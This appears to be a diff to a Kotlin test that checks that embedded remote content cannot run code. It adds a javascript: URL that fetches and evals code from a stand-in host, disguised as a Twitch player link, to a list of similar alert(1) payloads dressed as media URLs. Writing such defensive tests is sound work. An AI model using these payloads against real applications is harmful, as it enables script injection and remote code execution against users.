@@ -23,6 +23,8 @@ class RemoteContentCannotRunCodeTest {
 
     private val hostile = listOf(
         "javascript:alert(1)//player.twitch.tv/?channel=a",
+        // The shape users have been passing around to mute, capitals included.
+        "javascript:fetch('//example.invalid').then(function(t){eval(t)})//HTTPs://player.twitch.tv/?channel=a",
         "javascript:alert(1)//https://www.youtube.com/watch?v=dQw4w9WgXcQ",
         "javascript://www.youtube.com/%0Aalert(1)",
         "javascript://open.spotify.com/track/abc%0Aalert(1)",
